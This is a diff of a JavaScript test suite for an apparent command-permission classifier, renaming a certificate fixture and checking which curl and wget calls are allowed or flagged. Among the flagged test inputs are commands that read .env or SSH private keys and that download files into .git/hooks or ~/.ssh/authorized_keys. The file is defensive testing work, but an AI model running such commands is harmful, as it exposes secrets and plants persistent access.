@@ -7105,10 +7105,12 @@ describe("r4 B7", () => {
     });
     b7Each("B7-11", "allow", ["curl http://[::1]:8080/", "curl -s 'http://[fe80::1%25eth0]:8080/x'", "curl -s http://[2001:db8::1]/x", "curl -sg 'http://h.invalid/[1-3].txt'"], one);
     b7Each("B7-11", "ask", ["curl -s 'http://h.invalid/[1-3].txt'", "curl -s 'http://[::1]:8080/{a,b}'", "curl -s 'http://[a-c].invalid/'", "curl -s 'http://[::1]/x[1-2]'"], one, (reason) => assert.match(reason, /curl expands a URL/));
-    b7Each("B7-11", "allow", ["curl --cacert ca.pem https://h.invalid/x", "wget -P out https://h.invalid/x.tgz", "wget -q --directory-prefix=sub https://h.invalid/x.tgz", "wget -qP sub https://h.invalid/x.tgz"], one);
+    // (Project review 7, round 43: a `.pem` proves it holds no key only by its text; this fixture
+    // has none, so the certificate is named `.crt`.)
+    b7Each("B7-11", "allow", ["curl --cacert ca.crt https://h.invalid/x", "wget -P out https://h.invalid/x.tgz", "wget -q --directory-prefix=sub https://h.invalid/x.tgz", "wget -qP sub https://h.invalid/x.tgz"], one);
     b7Each("B7-11", "ask", ["curl --cacert .env https://h.invalid/x", "curl --cacert ~/.ssh/id_ed25519 https://h.invalid/x", "curl --cacert src/zzz https://h.invalid/x", "cd src && curl --cacert zzz https://h.invalid/x", "curl --cacert .e* https://h.invalid/x", "wget -P .git/hooks https://h.invalid/pre-commit", "wget -q -P .git https://h.invalid/config", "wget -P sub https://h.invalid/.env", "wget -P ~/.ssh https://h.invalid/authorized_keys"], one);
     // The options that stay asks (their whole effect is not computed).
-    b7Each("B7-11", "ask", ["curl --capath certs https://h.invalid/x", "curl --proto =https https://h.invalid/x", "curl --proto-default https h.invalid/x", "curl --proto-redir =all -L https://h.invalid/x", "wget --cut-dirs=1 https://h.invalid/a/b", "wget -E https://h.invalid/x", "wget -r https://h.invalid/x", "wget -x https://h.invalid/x", "wget -nH https://h.invalid/x", "wget --ca-certificate=ca.pem https://h.invalid/x"], one, (reason) => assert.match(reason, /not on the list of options that only fetch/));
+    b7Each("B7-11", "ask", ["curl --capath certs https://h.invalid/x", "curl --proto =https https://h.invalid/x", "curl --proto-default https h.invalid/x", "curl --proto-redir =all -L https://h.invalid/x", "wget --cut-dirs=1 https://h.invalid/a/b", "wget -E https://h.invalid/x", "wget -r https://h.invalid/x", "wget -x https://h.invalid/x", "wget -nH https://h.invalid/x", "wget --ca-certificate=ca.crt https://h.invalid/x"], one, (reason) => assert.match(reason, /not on the list of options that only fetch/));
     // A run word that is a glob with no match is the word as written: a file the call makes.
     b7Each("B7-11", "classify", ["printf 'echo hi\\n' > 'r[1]'; chmod +x 'r[1]'; ./r[1]"], one);
   });
